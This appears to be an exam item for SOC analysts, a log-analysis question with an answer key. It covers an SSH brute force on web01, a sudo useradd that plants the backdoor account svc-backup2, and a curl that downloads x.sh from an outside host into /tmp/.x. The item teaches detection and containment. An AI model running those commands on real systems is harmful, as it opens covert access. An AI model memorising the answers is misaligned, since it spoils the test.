@@ -1,0 +1,90 @@
+{
+  "id": "pbq-log-analysis-001",
+  "objective": "4.9",
+  "type": "log-analysis",
+  "topics": ["Log data", "Data sources"],
+  "prompt": "The SOC reviews the authentication log of Linux web server web01. The accounts ops (from the admin workstation 198.51.100.20) and monitor (from the monitoring host 192.0.2.10) are known to be legitimate. Study the exhibit and answer the questions.",
+  "payload": {
+    "exhibits": [
+      {
+        "id": "auth",
+        "title": "web01 /var/log/auth.log",
+        "lines": [
+          "Nov 14 01:58:12 web01 sshd[2104]: Accepted publickey for ops from 198.51.100.20 port 40122 ssh2: RSA SHA256:Qn3x0Zr1",
+          "Nov 14 02:03:41 web01 sshd[2155]: Accepted publickey for monitor from 192.0.2.10 port 33718 ssh2: ED25519 SHA256:Lw9pT7mK",
+          "Nov 14 02:11:03 web01 sshd[2211]: Failed password for root from 203.0.113.45 port 51522 ssh2",
+          "Nov 14 02:11:04 web01 sshd[2213]: Failed password for root from 203.0.113.45 port 51524 ssh2",
+          "Nov 14 02:11:04 web01 sshd[2215]: Failed password for root from 203.0.113.45 port 51526 ssh2",
+          "Nov 14 02:11:05 web01 sshd[2217]: Failed password for root from 203.0.113.45 port 51528 ssh2",
+          "Nov 14 02:11:06 web01 sshd[2219]: Failed password for root from 203.0.113.45 port 51530 ssh2",
+          "Nov 14 02:11:07 web01 sshd[2221]: Failed password for deploy from 203.0.113.45 port 51532 ssh2",
+          "Nov 14 02:11:07 web01 sshd[2223]: Failed password for deploy from 203.0.113.45 port 51534 ssh2",
+          "Nov 14 02:11:08 web01 sshd[2225]: Failed password for deploy from 203.0.113.45 port 51536 ssh2",
+          "Nov 14 02:11:09 web01 sshd[2227]: Accepted password for deploy from 203.0.113.45 port 51538 ssh2",
+          "Nov 14 02:11:09 web01 sshd[2227]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)",
+          "Nov 14 02:12:30 web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/sbin/useradd -m -s /bin/bash svc-backup2",
+          "Nov 14 02:13:02 web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/curl -o /tmp/.x http://198.51.100.99/x.sh"
+        ]
+      }
+    ],
+    "questions": [
+      {
+        "id": "attack",
+        "kind": "single",
+        "prompt": "What does the activity from the external address most closely represent?",
+        "options": [
+          "SSH brute force that succeeded against the deploy account",
+          "Password spraying against many accounts",
+          "Credential stuffing with leaked credential pairs",
+          "A port scan of the SSH service"
+        ],
+        "explanation": "Many rapid failures against one or two accounts (root, then deploy) from one source, ending in a success, is brute force. Spraying would be few attempts per account across many accounts."
+      },
+      {
+        "id": "source",
+        "kind": "dropdown",
+        "prompt": "Which IP address is the attacker?",
+        "options": ["198.51.100.20", "203.0.113.45", "192.0.2.10", "198.51.100.99"],
+        "explanation": "203.0.113.45 produced every failure and the successful password login. 198.51.100.20 and 192.0.2.10 are the known-good ops and monitor sources, and 198.51.100.99 is only the download host named in a later command."
+      },
+      {
+        "id": "compromise",
+        "kind": "lines",
+        "exhibit": "auth",
+        "prompt": "Select the line that shows the attacker gaining access.",
+        "explanation": "The Accepted password entry for deploy from 203.0.113.45 is the first success after the failures. The next line is the session being opened, not the authentication itself."
+      },
+      {
+        "id": "persistence",
+        "kind": "lines",
+        "exhibit": "auth",
+        "prompt": "Select the line that shows the attacker creating a backdoor account.",
+        "explanation": "The sudo useradd command created svc-backup2 with a home directory and a shell, giving the attacker a second way back in."
+      },
+      {
+        "id": "contain",
+        "kind": "multi",
+        "prompt": "Select every appropriate containment action.",
+        "options": [
+          "Block 203.0.113.45 at the perimeter firewall",
+          "Lock the deploy account and end its active session",
+          "Lock the new svc-backup2 account",
+          "Reboot web01 to clear the attacker’s session",
+          "Delete auth.log so the attack stops filling it",
+          "Disable the ops account"
+        ],
+        "explanation": "Block the source, lock the compromised and the new backdoor accounts. Rebooting loses volatile evidence and removes nothing, deleting the log destroys evidence, and ops is a verified legitimate account."
+      }
+    ]
+  },
+  "solution": {
+    "answers": {
+      "attack": 0,
+      "source": 1,
+      "compromise": [11],
+      "persistence": [13],
+      "contain": [0, 1, 2]
+    }
+  },
+  "explanation": "The log shows five failed root logins then three failed deploy logins in six seconds from 203.0.113.45 (brute force), then a successful password login as deploy. Within minutes the attacker used sudo to create the backdoor account svc-backup2 and to download a script from 198.51.100.99. The two earlier logins use public keys from known sources and are normal. Contain by blocking the source and locking both accounts while preserving the evidence; then investigate what the downloaded script did."
+}
